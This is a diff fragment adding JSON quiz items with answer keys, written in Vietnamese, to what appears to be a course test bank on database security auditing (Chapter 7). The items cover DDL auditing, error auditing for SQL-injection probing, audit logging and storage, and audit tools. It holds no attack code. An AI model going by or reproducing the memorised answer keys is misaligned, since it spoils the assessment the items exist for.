+    "question": "Theo bài giảng, DDL trong \"Kiểm toán hoạt động DDL\" là viết tắt của:",
+    "options": [
+      "Database description layer",
+      "Data description language",
+      "Data driven language",
+      "Database design language"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.52 (GT tr.152): \"Kiểm toán hoạt động DDL (Data description language)\""
+  },
+  {
+    "id": 628,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán hoạt động DDL có thể thực hiện sử dụng: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Hệ thống kiểm toán độc lập",
+      "So sánh các snapshot của các lược đồ CSDL",
+      "Sao lưu log giao dịch CSDL",
+      "Tính năng kiểm toán cung cấp bởi CSDL",
+      "So sánh các bản sao lưu toàn bộ CSDL"
+    ],
+    "answer": [
+      0,
+      1,
+      3
+    ],
+    "type": "MSQ",
+    "explanation": "SL C7 tr.52 (GT tr.152): \"Có thể thực hiện sử dụng: Tính năng kiểm toán cung cấp bởi CSDL; Sử dụng hệ thống kiểm toán độc lập; So sánh các snapshot của các lược đồ CSDL.\""
+  },
+  {
+    "id": 629,
+    "chapter": "Chương 7",
+    "question": "Dạng kiểm toán nào giúp phát hiện việc tin tặc chèn thêm các ký tự đặc biệt vào dữ liệu gây lỗi câu lệnh SQL để tìm lỗ hổng chèn mã SQL?",
+    "options": [
+      "Kiểm toán lỗi CSDL",
+      "Kiểm toán nguồn sử dụng CSDL",
+      "Kiểm toán hoạt động DDL",
+      "Kiểm toán việc thay đổi các dữ liệu nhạy cảm"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.55 (GT tr.152): \"Kiểm toán lỗi CSDL: ... Tin tặc chèn thêm các ký tự đặc biệt vào dữ liệu gây lỗi câu lệnh SQL để tìm lỗ hổng chèn mã SQL.\""
+  },
+  {
+    "id": 630,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán thay đổi mã nguồn của thủ tục, hàm, triger: Cần logs các thông tin: ...",
+    "options": [
+      "ai thực hiện sửa, nội dung thay đổi và thời gian",
+      "ai thực hiện sửa, bản ghi trước và sau thay đổi",
+      "ai thực hiện sửa, địa chỉ IP và thời gian",
+      "nội dung thay đổi, tên ứng dụng client và thời gian"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.57 (GT tr.152): \"Cần logs các thông tin: ai thực hiện sửa, nội dung thay đổi và thời gian\""
+  },
+  {
+    "id": 631,
+    "chapter": "Chương 7",
+    "question": "Đâu KHÔNG phải là thông tin cần ghi logs khi kiểm toán thay đổi đặc quyền và thông tin truy nhập?",
+    "options": [
+      "Bản ghi trước thay đổi và bản ghi sau thay đổi",
+      "Thay đổi mật khẩu",
+      "Thêm hoặc xóa người dùng, tài khoản đăng nhập và các vai trò",
+      "Thay đổi đặc quyền (có thể do người dùng hoặc vai trò)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.58 (GT tr.153): \"Các thông tin cần ghi logs có thể gồm: Thêm hoặc xóa người dùng, tài khoản đăng nhập và các vai trò; Các thay đổi với các ánh xạ giữa tài khoản đăng nhập và người dùng/vai trò; Thay đổi đặc quyền ...; Thay đổi mật khẩu; Thay đổi các thuộc tính an ninh ...\" (bản ghi trước/sau thay đổi thuộc kiểm toán dữ liệu nhạy cảm, tr.60)"
+  },
+  {
+    "id": 632,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán việc thay đổi các dữ liệu nhạy cảm: Dữ liệu lưu ngoài sự kiện xảy ra còn cần phải lưu thông tin ...",
+    "options": [
+      "địa chỉ IP và tên ứng dụng client",
+      "(bản ghi) trước thay đổi và bản ghi sau thay đổi",
+      "(bản ghi) sau thay đổi và lệnh SQL đã thực hiện",
+      "người thực hiện thay đổi và thời gian thay đổi"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.60 (GT tr.153): \"Dữ liệu lưu ngoài sự kiện xảy ra còn cần phải lưu thông tin (bản ghi) trước thay đổi và bản ghi sau thay đổi\""
+  },
+  {
+    "id": 633,
+    "chapter": "Chương 7",
+    "question": "Cần xem xét thực hiện giám sát và ghi logs thay đổi dữ liệu nhạy cảm trong những trường hợp thực sự cần thiết do ...",
+    "options": [
+      "lượng dữ liệu phát sinh có thể rất lớn",
+      "ảnh hưởng lớn đến hiệu năng vận hành CSDL",
+      "dữ liệu kiểm toán có thể bị đánh cắp",
+      "chi phí hệ thống kiểm toán độc lập cao"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.60 (GT tr.153): \"Cần xem xét thực hiện giám sát và ghi logs trong những trường hợp thực sự cần thiết do lượng dữ liệu phát sinh có thể rất lớn.\""
+  },
+  {
+    "id": 634,
+    "chapter": "Chương 7",
+    "question": "Xử lý dữ liệu giám sát, kiểm toán: Đăng nhập sai nhiều lần → ...",
+    "options": [
+      "Cảnh báo + Đổi mật khẩu",
+      "Ghi logs + Tạm khóa tài khoản",
+      "Cảnh báo + Tạm khóa tài khoản",
+      "Cảnh báo + Xóa tài khoản"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.61: \"Đăng nhập sai nhiều lần → Cảnh báo + Tạm khóa tài khoản\""
+  },
+  {
+    "id": 635,
+    "chapter": "Chương 7",
+    "question": "Nhược điểm của các tính năng giám sát – kiểm toán hỗ trợ bởi CSDL là:",
+    "options": [
+      "Phức tạp, đắt tiền",
+      "Tính năng hạn chế, độ an toàn không cao",
+      "Tính năng hạn chế, phức tạp",
+      "Ảnh hưởng nhiều đến hiệu năng vận hành của CSDL"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.62 (GT tr.149): \"Các tính năng giám sát – kiểm toán hỗ trợ bởi CSDL có: Ưu điểm: đơn giản, rẻ tiền; Nhược điểm: Tính năng hạn chế, độ an toàn không cao.\""
+  },
+  {
+    "id": 636,
+    "chapter": "Chương 7",
+    "question": "Các hệ thống giám sát – kiểm toán độc lập được thiết kế theo mô hình ... nên thường có độ an toàn cao.",
+    "options": [
+      "least privilege",
+      "zero-trust",
+      "client-server",
+      "defense-in-depth"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.62: \"Được thiết kế theo mô hình defense-in-depth nên thường có độ an toàn cao\""
+  },
+  {
+    "id": 637,
+    "chapter": "Chương 7",
+    "question": "Đâu KHÔNG phải là đặc điểm của các hệ thống giám sát – kiểm toán độc lập?",
+    "options": [
+      "Thường có độ an toàn cao",
+      "Xử lý độc lập nên ít ảnh hưởng đến hiệu năng vận hành của CSDL",
+      "Đơn giản, rẻ tiền",
+      "Cung cấp tính năng thu thập và xử lý dữ liệu phong phú"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.62: \"Các hệ thống giám sát – kiểm toán độc lập: Được thiết kế theo mô hình defense-in-depth nên thường có độ an toàn cao; Cung cấp tính năng thu thập và xử lý dữ liệu phong phú; Xử lý độc lập nên ít ảnh hưởng đến hiệu năng vận hành của CSDL.\" (\"đơn giản, rẻ tiền\" là ưu điểm của tính năng hỗ trợ bởi CSDL)"
+  },
+  {
+    "id": 638,
+    "chapter": "Chương 7",
+    "question": "Các kiến trúc của các hệ thống kiểm toán độc lập gồm mấy dạng?",
+    "options": [
+      "2",
+      "3",
+      "4",
+      "5"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.63: \"Các kiến trúc của các hệ thống kiểm toán độc lập: gồm 3 dạng kiến trúc sử dụng cho các mục đích sau\""
+  },
+  {
+    "id": 639,
+    "chapter": "Chương 7",
+    "question": "Đâu là một mục đích của các kiến trúc hệ thống kiểm toán độc lập?",
+    "options": [
+      "Kiểm tra tất cả các bản sao lưu cơ sở dữ liệu",
+      "Kiểm tra các yếu tố được tạo ra trong quá trình khôi phục",
+      "Kiểm tra cấu trúc dữ liệu bên ngoài cơ sở dữ liệu",
+      "Kiểm tra tất cả các giao tiếp với cơ sở dữ liệu"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.63: \"Kiểm tra cấu trúc dữ liệu nội bộ của cơ sở dữ liệu; Kiểm tra tất cả các giao tiếp với cơ sở dữ liệu; Kiểm tra các yếu tố được tạo ra bởi cơ sở dữ liệu trong quá trình hoạt động bình thường.\""
+  },
+  {
+    "id": 640,
+    "chapter": "Chương 7",
+    "question": "Lưu trữ dữ liệu kiểm toán: có thể lưu tại máy chủ CSDL hoặc sử dụng các hệ thống lưu trữ chuyên dụng (...)",
+    "options": [
+      "RAID, NAS, SAN,...",
+      "RAID, NAS, DAS,...",
+      "RAID, NFS, SAN,...",
+      "RAM, NAS, SAN,..."
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.67: \"Lưu tại máy chủ CSDL; Sử dụng các hệ thống lưu trữ chuyên dụng (RAID, NAS, SAN,...)\""
+  },
+  {
+    "id": 641,
+    "chapter": "Chương 7",
+    "question": "Nếu dữ liệu kiểm toán được lưu trong cùng CSDL chính, hoặc trong cùng máy chủ CSDL, cần có cơ chế giám sát bổ sung do dữ liệu kiểm toán có thể ...",
+    "options": [
+      "chiếm hết dung lượng đĩa và làm máy chủ CSDL ngừng hoạt động",
+      "chứa nhiều thông tin nhạy cảm cần bảo mật",
+      "ảnh hưởng lớn đến các thao tác khác và hiệu năng vận hành",
+      "bị đánh cắp và lạm dụng bởi người quản trị CSDL"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.67: \"Nếu dữ liệu kiểm toán được lưu trong cùng CSDL chính, hoặc trong cùng máy chủ CSDL, cần có cơ chế giám sát bổ sung do dữ liệu kiểm toán có thể chiếm hết dung lượng đĩa và làm máy chủ CSDL ngừng hoạt động\""
+  },
+  {
+    "id": 642,
+    "chapter": "Chương 7",
+    "question": "Các biện pháp bảo mật dữ liệu kiểm toán cần được thực hiện trên: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Các file lưu trữ trên máy client được giám sát",
+      "Các file lưu trữ trong máy chủ kiểm toán",
+      "Các file lưu trữ tại nơi lưu trữ lâu dài",
+      "Các file lưu trữ trong quá trình vận chuyển",
+      "Kho chứa dữ liệu kiểm toán"
+    ],
+    "answer": [
+      1,
+      2,
+      3,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C7 tr.68: \"Các biện pháp bảo mật cần được thực hiện trên: Kho chứa dữ liệu kiểm toán; Các file lưu trữ trong máy chủ kiểm toán; Các file lưu trữ trong quá trình vận chuyển; Các file lưu trữ tại nơi lưu trữ lâu dài.\""
+  },
+  {
+    "id": 643,
+    "chapter": "Chương 7",
+    "question": "Trong hình \"4 vị trí cần bảo mật dữ liệu kiểm toán\", các file kiểm toán lưu trữ (archived files) trên Auditing Server được sao chép sang ...",
+    "options": [
+      "Tape",
+      "Database",
+      "Auditing Data",
+      "SAN/NAS"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.69 (hình): \"4 vị trí cần bảo mật dữ liệu kiểm toán\" — nhãn hình: Database → Auditing System → Auditing Data → Archived files → \"Copying archived files to the SAN/NAS\" → Archived audit files."
+  },
+  {
+    "id": 644,
+    "chapter": "Chương 7",
+    "question": "Kiểm toán hệ thống kiểm toán: Dữ liệu kiểm toán có thể chứa nhiều thông tin nhạy cảm, nên cần được giám sát quá trình ...",
+    "options": [
+      "thu thập, xử lý",
+      "sử dụng, thay đổi",
+      "sao lưu, khôi phục",
+      "lưu trữ, vận chuyển"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.70: \"Kiểm toán hệ thống kiểm toán: Dữ liệu kiểm toán có thể chứa nhiều thông tin nhạy cảm, nên cần được giám sát quá trình sử dụng, thay đổi.\""
+  },
+  {
+    "id": 645,
+    "chapter": "Chương 7",
+    "question": "ApexSQL Audit, Enforcive, DB Audit, PowerBroker Auditor là:",
+    "options": [
+      "Một số hệ quản trị CSDL",
+      "Một số giải pháp sao lưu offsite",
+      "Một số công cụ kiểm toán CSDL",
+      "Một số công cụ mã hóa file sao lưu"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C7 tr.71: \"7.2.4 Một số công cụ kiểm toán CSDL: ApexSQL Audit; Enforcive; DB Audit; PowerBroker Auditor; Zabbix\""
   }
 ]
